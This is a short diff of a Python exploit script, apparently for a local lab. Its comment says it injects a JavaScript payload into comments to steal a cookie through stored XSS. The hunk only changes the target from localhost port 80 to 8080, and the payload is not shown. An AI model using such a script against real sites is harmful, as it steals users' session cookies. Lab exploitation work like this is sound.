@@ -5,7 +5,7 @@ Injecte un payload JavaScript dans les commentaires et récupère le cookie du m
 import time
 import requests
 
-TARGET_URL = "http://localhost:80"
+TARGET_URL = "http://localhost:8080"
 
 def exploit(base_url: str = TARGET_URL):
     print(f"[*] Début de l'exploitation XSS Stockée sur {base_url}...")
